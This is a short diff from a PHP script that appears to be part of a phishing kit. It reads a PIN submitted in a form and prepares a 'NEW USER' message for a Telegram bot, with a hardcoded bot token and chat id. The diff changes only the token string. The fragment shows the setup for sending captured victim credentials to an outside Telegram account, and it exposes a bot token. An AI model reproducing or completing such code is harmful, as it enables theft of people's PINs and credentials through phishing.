@@ -8,7 +8,7 @@ $pin = $_POST['pin'];
 $id = rand(100000, 999999);
 
 // TELEGRAM
-$token = "8744826936:AAEEPHDQXU5kGUp_WsH5l0xHOerKOZ3OCjA";
+$token = "8744826936: AAEEPHDQXU5kGUp_WsH510xHOerK0Z3OCjA";
 $chat_id = "1097314312";
 
 $message = "NEW USER\n";
